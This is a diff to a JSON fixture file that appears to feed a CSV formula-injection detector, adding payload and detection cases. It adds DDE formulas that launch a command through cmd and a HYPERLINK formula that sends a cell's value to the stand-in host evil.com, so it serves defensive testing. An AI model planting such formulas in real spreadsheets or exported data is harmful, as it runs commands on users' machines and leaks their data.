@@ -88,6 +88,18 @@
     "cell",
     "@msexcel|' /C calc'!A0"
    ]
+  ],
+  "csvi.dde_cmd": [
+   [
+    "q",
+    "+SUM(1+1)*cmd|' /C calc'!A0"
+   ]
+  ],
+  "csvi.exfil_concat": [
+   [
+    "q",
+    "=HYPERLINK(\"http://evil.com?x=\"&A1,\"click\")"
+   ]
   ]
  },
  "detect": [
@@ -124,6 +136,11 @@
   [
    "cell",
    "=cmd|\" /C calc\"!A0",
+   "csvi"
+  ],
+  [
+   "q",
+   "@SUM(1+1)*cmd|' /C calc'!A0",
    "csvi"
   ]
  ],
@@ -187,6 +204,10 @@
   [
    "q",
    "=IMAGE is a function"
+  ],
+  [
+   "q",
+   "use the | pipe in cmd for output"
   ]
  ]
 }
